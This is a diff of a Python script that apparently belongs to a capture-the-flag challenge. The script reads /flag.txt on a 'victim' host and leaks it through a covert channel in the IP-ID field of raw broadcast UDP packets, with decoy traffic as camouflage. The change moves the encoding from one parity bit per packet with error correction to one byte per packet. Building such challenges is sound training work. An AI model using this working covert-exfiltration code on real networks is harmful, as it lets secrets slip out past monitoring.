@@ -1,19 +1,14 @@
 #!/usr/bin/env python3
-"""GHOST transmitter — covert exfiltration over IP-ID parity (raw sockets, no deps).
+"""GHOST transmitter — covert exfiltration over the IP-ID low byte (raw sockets).
 
-Runs on the victim. Reads the flag from /flag.txt, turns it into a frame with
-ghost_codec (Hamming(7,4) + block interleaver + CCSDS sync marker) and leaks it
-one bit per packet: the parity (popcount mod 2) of each carrier packet's 16-bit
-IP identification field equals the next frame bit.
+Runs on the victim. Reads the flag from /flag.txt, frames it with ghost_codec
+(SYNC || length || flag) and leaks it **one byte per packet**: the low 8 bits of
+each carrier packet's IP identification field carry the next frame byte, while
+the high 8 bits are random so the IDs look normal.
 
-To hide the channel and force the solver to actually use the error-correcting
-code, the transmitter also emits decoy packets on other UDP ports and injects a
-few short burst errors into every frame's payload (never into the clean sync
-marker). The block interleaver spreads each burst across many codewords, so one
-burst stays within Hamming's one-error-per-codeword budget.
-
-Everything is sent as a directed broadcast so it floods the segment and a
-passive sniffer on the bridge sees it — no need to be in the forwarding path.
+Decoy packets on other UDP ports provide light camouflage, so the player still
+has to spot which flow is the carrier. Everything is a directed broadcast and
+therefore visible to a passive sniffer on the bridge — no MITM needed.
 """
 import os
 import sys
@@ -25,22 +20,16 @@ import struct
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 import ghost_codec as gc
 
-IFACE            = os.environ.get("GHOST_IFACE", "eth1")
-FLAG_PATH        = os.environ.get("GHOST_FLAG_FILE", "/flag.txt")
-SRC_IP           = os.environ.get("GHOST_SRC_IP", "192.168.0.2")
-DST_IP           = "192.168.0.255"          # directed broadcast: floods the segment
-CARRIER_DPORT    = 1337
-DECOY_DPORTS     = [137, 5353, 9100, 161]
-BIT_INTERVAL     = float(os.environ.get("GHOST_INTERVAL", "0.03"))
-DECOY_PROB       = 0.3                       # lighter camouflage -> carrier easier to spot
-BURSTS_PER_FRAME = (1, 1)                    # one short burst per frame (still forces FEC use)
-BURST_LEN        = (2, 4)                    # length of each burst (<= interleave depth)
+IFACE         = os.environ.get("GHOST_IFACE", "eth1")
+FLAG_PATH     = os.environ.get("GHOST_FLAG_FILE", "/flag.txt")
+SRC_IP        = os.environ.get("GHOST_SRC_IP", "192.168.0.2")
+DST_IP        = "192.168.0.255"              # directed broadcast: floods the segment
+CARRIER_DPORT = 1337
+DECOY_DPORTS  = [137, 5353, 9100, 161]
+BYTE_INTERVAL = float(os.environ.get("GHOST_INTERVAL", "0.05"))
+DECOY_PROB    = 0.3
 
 ETH_P_ALL = 0x0003
-
-
-def parity16(x):
-    return bin(x).count("1") & 1
 
 
 def get_mac(iface):
@@ -78,11 +67,9 @@ def eth_frame(dst_mac, src_mac, payload):
     return dst_mac + src_mac + struct.pack("!H", 0x0800) + payload
 
 
-def ipid_for_bit(bit):
-    r = random.getrandbits(16)
-    if parity16(r) != bit:
-        r ^= 1
-    return r
+def ipid_for_byte(value):
+    """16-bit IP-ID whose low byte is `value` and whose high byte is random."""
+    return (random.getrandbits(8) << 8) | (value & 0xff)
 
 
 def one_packet(src_mac, src_ip, dst_ip, ident, dport, data):
@@ -95,30 +82,20 @@ def main():
     with open(FLAG_PATH, "rb") as f:
         flag = f.read().strip()
 
-    frame = gc.frame_bits(flag)                 # preamble(32) + coded payload
-    pre_len = gc.PREAMBLE_LEN
-
+    frame = gc.frame_bytes(flag)
     s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(ETH_P_ALL))
     s.bind((IFACE, 0))
     src_mac = get_mac(IFACE)
 
     while True:
-        # burst-error positions, payload only — the sync marker stays clean
-        noise = set()
-        for _ in range(random.randint(*BURSTS_PER_FRAME)):
-            start = random.randrange(pre_len, len(frame) - BURST_LEN[1])
-            for i in range(start, start + random.randint(*BURST_LEN)):
-                noise.add(i)
-
-        for idx, bit in enumerate(frame):
-            tx = bit ^ (1 if idx in noise else 0)
-            s.send(one_packet(src_mac, SRC_IP, DST_IP, ipid_for_bit(tx),
+        for value in frame:
+            s.send(one_packet(src_mac, SRC_IP, DST_IP, ipid_for_byte(value),
                               CARRIER_DPORT, b"GHOSTBEACON"))
             if random.random() < DECOY_PROB:
                 decoy = bytes(random.randint(4, 20))
                 s.send(one_packet(src_mac, SRC_IP, DST_IP, random.getrandbits(16),
                                   random.choice(DECOY_DPORTS), decoy))
-            time.sleep(BIT_INTERVAL)
+            time.sleep(BYTE_INTERVAL)
 
 
 if __name__ == "__main__":
